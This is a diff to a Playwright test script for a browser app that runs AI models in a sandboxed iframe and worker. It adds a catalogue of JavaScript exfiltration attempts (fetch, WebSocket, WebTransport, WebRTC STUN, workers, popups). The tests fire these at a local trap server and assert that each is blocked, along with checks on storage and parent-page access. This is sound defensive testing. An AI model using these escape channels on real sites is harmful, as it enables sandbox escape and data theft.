@@ -17,11 +17,14 @@ import urllib.request
 from pathlib import Path
 
 from PIL import Image
-from playwright.sync_api import expect, sync_playwright
+from playwright.sync_api import Error, expect, sync_playwright
 
 PAGE = 'http://localhost:4175/'
 PHONE = 'iPhone 15 Pro Max'
+CLIP = str(Path(__file__).parent / 'media/pelota.mp4')
 
+# All the ways that there are in a worker
+FRESH = '''for (const go of [(s) => fetch(s).catch(() => {}), (s) => { const o = new XMLHttpRequest(); o.open('GET', s); o.send() }, (s) => new WebSocket(s.replace('http', 'ws')), (s) => new EventSource(s), (s) => importScripts(s), (s) => import(s).catch(() => {}), (s) => new WebTransport(s.replace('http', 'https'))]) try { go(OUT) } catch {}'''
 # Every way a page has of sending something, tried from inside the page itself
 OUT = 'http://127.0.0.1:4999/'
 ESCAPES = {
@@ -39,10 +42,37 @@ ESCAPES = {
     'events': 'new EventSource(OUT)',
     'video': "const o = document.createElement('video'); o.src = OUT; o.load()",
     'worker': 'new Worker(OUT)',
-    'inside a worker': "new Worker(URL.createObjectURL(new Blob(['fetch(' + JSON.stringify(OUT) + ').catch(() => {}); new WebSocket(' + JSON.stringify(OUT.replace('http', 'ws')) + ')'])))",
+    # Newly made, a worker has again all that has been taken away from the page: here only the policy stops it
+    'inside a worker': "new Worker(URL.createObjectURL(new Blob([FRESH.replace('OUT', JSON.stringify(OUT))])))",
+    # It goes by a way of its own, which the security policy does not see
+    'call': "const o = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:4998' }] }); o.createDataChannel('foto'); o.createOffer().then((oOffer) => o.setLocalDescription(oOffer))",
+    'transport': "new WebTransport(OUT.replace('http', 'https'))",
     'popup': 'window.open(OUT)',
     'navigation': 'location.href = OUT',
 }
+
+# The room of the artificial intelligence has less than a page: not even the site of the app, nor what it keeps
+OWN = {
+    'the site of the app': "new Promise((fnDone) => { const o = new Worker(URL.createObjectURL(new Blob(['fetch(\"http://localhost:4175/fuentes.txt\").then(() => postMessage(\"open\"), () => postMessage(\"stopped\"))']))); o.onmessage = ({ data }) => fnDone(data) })",
+    'the projects': "new Promise((fnDone) => { const o = indexedDB.open('offrame'); o.onsuccess = () => fnDone('open'); o.onerror = () => fnDone('stopped') })",
+    'the notes': "localStorage.length",
+    'the models that are kept': "caches.keys()",
+    'the page that opened it': "parent.document.title",
+    'the address of the app': "parent.location.href",
+}
+# The same room, with something added to its code
+CHANGED = """async () => {
+  const oOther = document.createElement('iframe')
+  oOther.sandbox.add('allow-scripts')
+  oOther.srcdoc = document.querySelector('iframe').srcdoc.replace('<script>', "<script>parent.postMessage({ fell: 'open' }, '*');")
+  const oSaid = new Promise((fnDone) => addEventListener('message', ({ source, data }) => source === oOther.contentWindow && fnDone(data.fell)))
+  document.body.append(oOther)
+  const sSaid = await Promise.race([oSaid, new Promise((fnDone) => setTimeout(() => fnDone('stopped'), 1500))])
+  oOther.remove()
+  return sSaid
+}"""
+# And where the model itself runs there is not even a page
+INSIDE = ['fetch', 'XMLHttpRequest', 'WebSocket', 'EventSource', 'WebTransport', 'RTCPeerConnection', 'importScripts', 'indexedDB', 'caches', 'BroadcastChannel', 'Worker']
 
 
 class Trap:
@@ -55,6 +85,14 @@ class Trap:
         self.aHeard = []
         self.oSocket = socket.create_server(('127.0.0.1', 4999))
         threading.Thread(target=self.wait, daemon=True).start()
+        # Calls do not knock at the door: they throw letters
+        self.oLetters = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        self.oLetters.bind(('127.0.0.1', 4998))
+        threading.Thread(target=self.read, daemon=True).start()
+
+    def read(self):
+        while True:
+            self.aHeard.append(f'letter of {len(self.oLetters.recv(2048))} bytes')
 
     def wait(self):
         while True:
@@ -91,6 +129,32 @@ def edit_photo(oPage, sPhoto: str) -> bytes:
         oSave.click()
     oPage.get_by_role('button', name='Guardar y volver al menú').click()
     return Path(oWait.value.path()).read_bytes()
+
+
+def try_escapes(oWhere, oPage, oTrap):
+    """From a page or from what there is inside it."""
+    for sName, sTry in ESCAPES.items():
+        try:
+            oWhere.evaluate(f"([OUT, FRESH]) => {{ try {{ {sTry} }} catch {{}} }}", [OUT + sName, FRESH])
+        except Error:
+            # It has lost itself trying to get out
+            assert sName == 'navigation', sName
+        oPage.wait_for_timeout(1500 if sName == 'call' else 400)
+        assert not oTrap.aHeard, (sName, oTrap.aHeard)
+        assert oPage.url == PAGE and len(oPage.context.pages) == 1, (sName, oPage.url)
+
+
+def open_room(oPage):
+    """The room is open while something is being chosen in a video."""
+    oPage.get_by_role('button', name='Privacidad y ajustes').first.click()
+    oPage.get_by_role('button', name='Abrir las pruebas').click()
+    oPage.get_by_role('button', name='Descargar los modelos').click()
+    expect(oPage.get_by_text('Ya están en este dispositivo')).to_be_visible(timeout=300_000)
+    oPage.get_by_label('Vídeo con alguien').set_input_files(CLIP)
+    oPage.get_by_role('button', name='Elegir qué seguir').click()
+    expect(oPage.get_by_text('Toca lo que quieras seguir')).to_be_visible(timeout=120_000)
+    [oRoom] = [oFrame for oFrame in oPage.frames if oFrame != oPage.main_frame]
+    return oRoom, oPage.workers[-1]
 
 
 # Everything that is kept in the device, as it is kept
@@ -134,14 +198,30 @@ with sync_playwright() as p:
 
     oTrap = Trap()
     urllib.request.urlopen(OUT + 'hola').read()
-    assert oTrap.aHeard, 'The trap itself does not hear anything'
+    oLetter = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    oLetter.sendto(b'hola', ('127.0.0.1', 4998))
+    oPage.wait_for_timeout(300)
+    assert len(oTrap.aHeard) == 2, 'The trap itself does not hear everything'
     oTrap.aHeard.clear()
-    for sName, sTry in ESCAPES.items():
-        oPage.evaluate(f"(OUT) => {{ try {{ {sTry} }} catch {{}} }}", OUT + sName)
-        oPage.wait_for_timeout(400)
-        assert not oTrap.aHeard, (sName, oTrap.aHeard)
-        assert oPage.url == PAGE and len(oContext.pages) == 1, (sName, oPage.url)
-    print('Stopped:', ', '.join(ESCAPES))
+    try_escapes(oPage, oPage, oTrap)
+    print('Stopped in the page:', ', '.join(ESCAPES))
+
+    oPage.reload()
+    oRoom, oMind = open_room(oPage)
+    assert oMind.url.startswith('blob:null/') and oRoom.evaluate('origin') == 'null', 'The room has an address'
+    for sName, sTry in OWN.items():
+        sSaid = oRoom.evaluate(f"async () => {{ try {{ return String(await ({sTry})) }} catch (oError) {{ return oError === 0 ? 'open' : 'stopped' }} }}")
+        assert sSaid == 'stopped', (sName, sSaid)
+    print('Out of reach of the room:', ', '.join(OWN))
+    THERE = '(aNames) => aNames.filter((sName) => self[sName] !== undefined)'
+    assert not (aThere := oMind.evaluate(THERE, INSIDE)), aThere
+    assert (aThere := oRoom.evaluate(THERE, INSIDE)) == ['Worker'], aThere
+    print('Not even there where the model runs:', ', '.join(INSIDE))
+    assert oPage.evaluate(CHANGED) == 'stopped', 'The room runs code that is not its own'
+    print('With a single letter changed, the code of the room does not run')
+    try_escapes(oRoom, oPage, oTrap)
+    print('Stopped in the room too')
+    oPage.reload()
 
     oPage.evaluate('navigator.serviceWorker.ready')
     oPage.wait_for_timeout(1500)
